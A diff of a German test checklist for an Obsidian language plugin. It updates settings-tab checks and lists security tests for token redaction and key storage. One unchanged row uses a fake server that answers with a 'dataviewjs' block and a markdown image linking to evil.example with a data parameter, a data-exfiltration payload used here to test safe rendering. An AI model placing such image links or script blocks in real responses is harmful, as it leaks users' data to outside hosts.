@@ -77,6 +77,8 @@ C deshalb rot bleibt, ist das ein protokollierter roter Punkt mit Grund, keine R
 
 ## Prüfpunkte
 
+Vor Abschnitt A prüft der Treiber, ob die Plugin-Stile geladen sind, und bricht sonst ab.
+
 Stand des letzten Laufs: **2026-09-11, 10:1x CEST** (Fix-Runde 1 nach der Review), Obsidian **1.14.0**, Zweitinstanz auf
 `:9341`, Vault `$STAGING_VAULTS_DIR/lingotuner`, Endpunkt LM Studio `127.0.0.1:1234`
 (`qwen/qwen3.6-27b`, vom Treiber aus der Modellliste des Servers gewählt — siehe
@@ -128,7 +130,8 @@ Rollbereich geworden; C9/C9b tragen seitdem eine andere Frage, C11/C11b/C9c sind
 | V1 | Token geht als Platzhalter an den Server, im Ergebnis steht das Original | Fake-Server zeichnet den Body auf und spiegelt den Platzhalter, den er sah; Eingabe über `api.tune` mit `Bearer <≥16 Zeichen>`: im Body kein Original, ein `[redacted-…]`, im Ergebnis das Original zurück | grün | 2026-10-09 |
 | V2 | Schlüssel steht nicht mehr in `data.json`, der Server bekommt ihn trotzdem | Endpunkt **mit** Klartext-Schlüssel setzen, `llm.resolve({ force: true })`, dann `data.json` lesen: kein Schlüssel, `secretId` da; am Server `Authorization: Bearer <Schlüssel>` | grün | 2026-10-09 |
 | V3 | Antwort mit Code-Block-Prozessor und Bild rendert als Text | Panel-Lauf, der Server antwortet mit einem ```` ```dataviewjs ````-Block und `![x](https://evil.example/?d=…)`: im `.okit-stream-body` kein `img`, kein `pre`, der Text zeigt „dataviewjs“ | grün | 2026-10-09 |
-| H2 | Einstellungen: jedes Öffnen baut den Tab neu auf | dreimal hintereinander die Einstellungen des Plugins öffnen und schließen: eine Marke im Tab-Container, die das Vorgänger-Öffnen hinterließ, ist beim nächsten Öffnen weg (der Aufbau leert den Container). Gegenprobe: baut `hide()` den Haken `installTabRefreshOnOpen` ab, bleibt die Marke vom zweiten Öffnen an stehen (Kit-Vertrag, Obsidian 1.14.5: das Öffnen ruft `renderTab()`) | grün | 2026-10-25 |
+| H2 | Einstellungen: jedes Öffnen zeigt den aktuellen Stand | ein Preset bei geschlossenem Tab anlegen, Einstellungen öffnen: die Zeile steht unter „Saved presets“; Preset entfernen, neu öffnen: die Zeile ist weg. Gelesen mit dem Dach-Baustein `oeffnePluginEinstellungen`/`oeffneBereich`. Gegenprobe: ohne `installUpdateOnShow` im Tab rot (0/0/0, gemessen am Stand 93da9ac) | grün | 2026-12-11 |
+| H3 | Einstellungen: Warnzeichen nur, wo etwas fehlt | ohne Endpunkt-Zeile steht an „Connection“ die Warnung „No endpoint set up“; kommt die Zeile zurück, verschwindet sie auf der offenen Seite. Bild mit `--bilder` (`settings-warnung.png`) | grün | 2026-12-11 |
 | ML1 | Modellzeile: eine Zeile, zwei Modelle, Name, Ansage | gegen einen Stub mit **zwei** Modellen: genau eine `.okit-model-bar` in `.lt-model-row`, das Dropdown trägt „Automatisch“ und beide Modelle, hat einen `aria-label`, „Neu laden“ (echter Klick) sagt „2 Modelle geladen“ an (`aria-live`) | grün | 2026-10-25 |
 | ML2 | Modellzeile: der Wechsel wirkt | Wahl B im Dropdown: `llm.modelInUse()` meldet B, ein Lauf schickt B (der Stub schneidet den Body mit); das Zeilen-Modell war vorher A (Gegenprobe) | grün | 2026-10-25 |
 | ML3 | Modellzeile: Denk-Steuerung in der Zeile | `.okit-model-bar .okit-thinking-control` genau einmal, im Panel insgesamt einmal, in `.lt-run-row` keiner (Gegenprobe); seit Kit 0.73.0 ist die Steuerung ein Dropdown, kein Knopf | grün | 2026-11-01 |
